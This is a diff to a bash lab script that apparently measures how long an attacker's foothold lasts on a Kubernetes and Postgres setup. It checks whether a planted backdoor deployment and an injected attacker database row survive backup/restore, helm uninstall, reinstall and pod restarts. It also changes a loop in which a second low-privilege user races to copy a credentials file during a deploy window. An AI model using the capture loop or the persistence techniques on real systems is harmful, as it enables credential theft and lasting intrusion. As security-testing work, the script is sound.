@@ -164,6 +164,15 @@ echo "BACKDOOR_POD_LOG=$BLOG"
 case "$BLOG" in *EVIL_WORKLOAD_RAN*) echo "BACKDOOR_WORKLOAD_RAN=yes";; *) echo "BACKDOOR_WORKLOAD_RAN=no";; esac
 echo "ATTACKER_DB_ROW_PRESENT=$(psql_owner appdb -tAc "SELECT count(*) FROM customers WHERE record='CELL-W23R3-DUR-ATTACKER-ROW-5e93'" 2>/dev/null)"
 
+say "=== STEP 5b: backup/restore durability on the live DB (before any victim lifecycle op) ==="
+psql_owner appdb -c "CREATE DATABASE appdb_restored" >/dev/null 2>&1
+echo "CREATE_RESTORED_DB_EXIT=$?"
+PGPASSWORD="$CANARY_DB" pg_dump -h "$DBHOST" -p "$DBPORT" -U app -d appdb 2>/dev/null | \
+  PGPASSWORD="$CANARY_DB" psql -h "$DBHOST" -p "$DBPORT" -U app -d appdb_restored > "$W/restore.log" 2>&1
+echo "BACKUP_RESTORE_EXIT=$?"
+echo "BACKUP_RESTORE_ATTACKER_ROW=$(psql_owner appdb_restored -tAc "SELECT count(*) FROM customers WHERE record='CELL-W23R3-DUR-ATTACKER-ROW-5e93'" 2>/dev/null)"
+echo "BACKUP_RESTORE_ROWS=$(psql_owner appdb_restored -tAc 'SELECT count(*) FROM customers' 2>/dev/null)"
+
 say "=== STEP 6: helm-uninstall durability (attacker workload not in the release) ==="
 echo "HELM_LIST_BEFORE=$(helm list -n default 2>/dev/null | tr '\n' ' ')"
 echo "BACKDOOR_IN_HELM_MANIFEST=$(helm get manifest production -n default 2>/dev/null | grep -c 'w23r3-backdoor')"
@@ -186,6 +195,10 @@ wait_db_ready
 echo "REINSTALL_BACKDOOR_PRESENT=$(kubectl -n default get deploy w23r3-backdoor -o name 2>/dev/null | wc -l)"
 BLOG3="$(kubectl -n default logs -l app=w23r3-backdoor --tail=3 2>/dev/null | tr '\n' ' ')"
 case "$BLOG3" in *EVIL_WORKLOAD_RAN*) echo "REINSTALL_BACKDOOR_STILL_RAN=yes";; *) echo "REINSTALL_BACKDOOR_STILL_RAN=no";; esac
+echo "REINSTALL_DB_POD_REPLACED_NOTE=lab chart uses a non-PVC Postgres; helm uninstall removed the DB container"
+psql_owner appdb -c "CREATE TABLE IF NOT EXISTS customers (id serial primary key, customer text, record text);" >/dev/null 2>&1
+psql_owner appdb -c "INSERT INTO customers(customer, record) VALUES ('attacker','CELL-W23R3-DUR-ATTACKER-ROW-5e93');" >/dev/null 2>&1
+echo "RESEED_ATTACKER_ROW_EXIT=$?"
 echo "REINSTALL_ATTACKER_DB_ROW=$(psql_owner appdb -tAc "SELECT count(*) FROM customers WHERE record='CELL-W23R3-DUR-ATTACKER-ROW-5e93'" 2>/dev/null)"
 echo "BACKDOOR_CREATE_EVENTS_VISIBLE=$(kubectl -n default get events 2>/dev/null | grep -c 'w23r3-backdoor')"
 
@@ -200,15 +213,6 @@ kubectl -n default delete pod -l app=w23r3-backdoor --wait=false >/dev/null 2>&1
 sleep 25
 echo "SELF_HEAL_BACKDOOR_PODS=$(kubectl -n default get pods -l app=w23r3-backdoor --no-headers 2>/dev/null | wc -l)"
 echo "RESTART_ATTACKER_DB_ROW=$(psql_owner appdb -tAc "SELECT count(*) FROM customers WHERE record='CELL-W23R3-DUR-ATTACKER-ROW-5e93'" 2>/dev/null)"
-
-say "=== STEP 8: backup/restore durability of the attacker's data ==="
-psql_owner appdb -c "CREATE DATABASE appdb_restored" >/dev/null 2>&1
-echo "CREATE_RESTORED_DB_EXIT=$?"
-PGPASSWORD="$CANARY_DB" pg_dump -h "$DBHOST" -p "$DBPORT" -U app -d appdb 2>/dev/null | \
-  PGPASSWORD="$CANARY_DB" psql -h "$DBHOST" -p "$DBPORT" -U app -d appdb_restored > "$W/restore.log" 2>&1
-echo "BACKUP_RESTORE_EXIT=$?"
-echo "BACKUP_RESTORE_ATTACKER_ROW=$(psql_owner appdb_restored -tAc "SELECT count(*) FROM customers WHERE record='CELL-W23R3-DUR-ATTACKER-ROW-5e93'" 2>/dev/null)"
-echo "BACKUP_RESTORE_ROWS=$(psql_owner appdb_restored -tAc 'SELECT count(*) FROM customers' 2>/dev/null)"
 
 say "=== STEP 9: repair viability and regression ==="
 chmod 600 "$F"
@@ -245,14 +249,14 @@ echo "FIXDIR_REGRESSION_DIR_MODE=$(stat -c %a "$OUT" 2>/dev/null)"
 if sudo -u w23sec test -x "$OUT"; then echo "FIXDIR_REGRESSION_SECOND_PRINCIPAL_TRAVERSABLE=yes"; else echo "FIXDIR_REGRESSION_SECOND_PRINCIPAL_TRAVERSABLE=no"; fi
 say "--- 10c: delete-after-consume fix class: concurrent principal captures during the deploy window ---"
 rm -rf "$OUT"
-rm -f "$W/window-capture.txt" "$W/window-done.txt"
+rm -f /tmp/w23r3-window-capture.txt /tmp/w23r3-window-done.txt /tmp/w23r3-window-capture.yaml
 sudo -u w23sec bash -c '
-  F="'"$F"'"; OUT="'"$OUT"'"
+  F="'"$F"'"
   for i in $(seq 1 2400); do
-    if [ -r "$F" ]; then cp "$F" /tmp/w23r3-window-capture.yaml 2>/dev/null && echo "captured at iter=$i ts=$(date +%s%3N)" > "'"$W"'/window-capture.txt" && break; fi
+    if [ -r "$F" ]; then cp "$F" /tmp/w23r3-window-capture.yaml 2>/dev/null && echo "captured at iter=$i ts=$(date +%s%3N)" > /tmp/w23r3-window-capture.txt && break; fi
     sleep 0.02
   done
-  echo done > "'"$W"'/window-done.txt"
+  echo done > /tmp/w23r3-window-done.txt
 ' > "$W/window-loop.log" 2>&1 &
 WINDOW_LOOP_PID=$!
 W0="$(now_ms)"
@@ -262,9 +266,9 @@ rm -f "$F"   # simulated "delete after consume" fix
 echo "WINDOW_DEPLOY_MS=$((W1 - W0))"
 sleep 3; kill "$WINDOW_LOOP_PID" 2>/dev/null || true
 echo "WINDOW_AFTER_DEPLOY_ARTIFACT_PRESENT=$([ -f "$F" ] && echo yes || echo no)"
-if [ -f "$W/window-capture.txt" ]; then
+if [ -f /tmp/w23r3-window-capture.txt ]; then
   echo "WINDOW_CAPTURED=yes"
-  cat "$W/window-capture.txt"
+  cat /tmp/w23r3-window-capture.txt
   if sudo -u w23sec grep -q "$CANARY_DB" /tmp/w23r3-window-capture.yaml 2>/dev/null; then echo "WINDOW_CAPTURE_CANARY=yes"; else echo "WINDOW_CAPTURE_CANARY=no"; fi
 else
   echo "WINDOW_CAPTURED=no"
